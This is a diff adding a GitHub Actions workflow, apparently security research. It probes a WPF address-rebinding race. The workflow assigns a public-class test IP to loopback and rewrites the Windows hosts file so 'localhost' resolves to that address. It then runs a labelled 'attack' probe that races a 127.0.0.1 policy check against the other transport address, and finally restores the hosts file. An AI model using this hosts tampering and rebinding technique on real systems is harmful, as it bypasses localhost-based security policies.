@@ -1,0 +1,85 @@
+name: L50R4 WPF public-class rebind via localhost hosts flip
+on:
+  push:
+    branches:
+      - 'apex-l50r4*'
+      - 'apex-l50r*'
+jobs:
+  probe:
+    runs-on: windows-latest
+    timeout-minutes: 20
+    steps:
+      - uses: actions/checkout@v4
+      - name: Build
+        shell: pwsh
+        run: |
+          $ErrorActionPreference='Stop'
+          dotnet build probe/l50/httplistener/L50HttpListener.csproj -c Release -v q
+          if ($LASTEXITCODE -ne 0) { throw "httplistener build failed" }
+          dotnet build probe/l50/probe/L50Probe.csproj -c Release -v q
+          if ($LASTEXITCODE -ne 0) { throw "probe build failed" }
+          Write-Host "BUILD_OK"
+      - name: Assign public-class IP to loopback
+        shell: pwsh
+        timeout-minutes: 3
+        run: |
+          $ErrorActionPreference='Continue'
+          netsh interface ipv4 add address name="Loopback Pseudo-Interface 1" address=203.0.113.10 mask=255.255.255.255 2>&1 | Select-Object -Last 1
+          Start-Sleep -Seconds 2
+          Write-Host "LOOPBACK_PUBLIC_IP_ASSIGNED=$([bool](Get-NetIPAddress -IPAddress 203.0.113.10 -ErrorAction SilentlyContinue))"
+      - name: Probe localhost hosts-flip resolution
+        shell: pwsh
+        timeout-minutes: 3
+        run: |
+          $ErrorActionPreference='Continue'
+          $hosts = "$env:SystemRoot\System32\drivers\etc\hosts"
+          Get-Content $hosts | Where-Object { $_ -notmatch 'localhost' } | Set-Content $hosts
+          Add-Content $hosts '203.0.113.10 localhost'
+          Clear-DnsClientCache
+          Start-Sleep -Seconds 1
+          Write-Host '--- custom resolve after localhost flip ---'
+          try { [System.Net.Dns]::GetHostAddresses('localhost') | ForEach-Object { Write-Host "RESOLVE $_" } } catch { Write-Host "RESOLVE_EX $($_.Exception.GetType().Name)" }
+          Write-Host '--- Resolve-DnsName localhost ---'
+          Resolve-DnsName -Name localhost -Type A -ErrorAction SilentlyContinue | Select-Object Name,IPAddress | Format-Table | Out-String | Write-Host
+      - name: Attack with flipped localhost
+        shell: pwsh
+        timeout-minutes: 5
+        run: |
+          $ErrorActionPreference='Continue'
+          $repo=(Get-Location).Path
+          $httpl = Join-Path $repo 'probe\l50\httplistener\bin\Release\net11.0-windows\L50HttpListener.dll'
+          $probe = Join-Path $repo 'probe\l50\probe\bin\Release\net11.0-windows\L50Probe.dll'
+          $hosts = "$env:SystemRoot\System32\drivers\etc\hosts"
+          $log = Join-Path $env:RUNNER_TEMP 'l50r4-attack.log'
+          Get-Content $hosts | Where-Object { $_ -notmatch 'localhost' } | Set-Content $hosts
+          Add-Content $hosts '127.0.0.1 localhost'
+          Clear-DnsClientCache
+          Remove-Item $log -ErrorAction SilentlyContinue
+          $lp = Start-Process -FilePath dotnet -ArgumentList "`"$httpl`" 5591 `"$log`"" -WindowStyle Hidden -PassThru
+          Start-Sleep -Seconds 3
+          Write-Host '=== PROBE race attack via localhost: policy 127.0.0.1 -> transport 203.0.113.10 ==='
+          & dotnet $probe 'http://localhost:5591/img.png' race 203.0.113.10 2>&1 | ForEach-Object { Write-Host $_ }
+          Start-Sleep -Seconds 3
+          Write-Host '--- attack listener log ---'
+          if (Test-Path $log) { Get-Content $log } else { Write-Host 'NO_LOG_FILE' }
+          if (-not $lp.HasExited) { Stop-Process -Id $lp.Id -Force -ErrorAction SilentlyContinue }
+      - name: Cleanup
+        if: always()
+        continue-on-error: true
+        shell: pwsh
+        timeout-minutes: 3
+        run: |
+          $ErrorActionPreference='Continue'
+          $hosts = "$env:SystemRoot\System32\drivers\etc\hosts"
+          for ($i=0; $i -lt 10; $i++) {
+            try {
+              $lines = Get-Content $hosts | Where-Object { $_ -notmatch 'localhost' }
+              [System.IO.File]::WriteAllLines($hosts, $lines)
+              break
+            } catch { Start-Sleep -Milliseconds 500 }
+          }
+          Add-Content $hosts '127.0.0.1 localhost'
+          Clear-DnsClientCache
+          netsh interface ipv4 delete address name="Loopback Pseudo-Interface 1" address=203.0.113.10 2>&1 | Select-Object -Last 1
+          Write-Host "CLEANUP_DONE"
+          exit 0
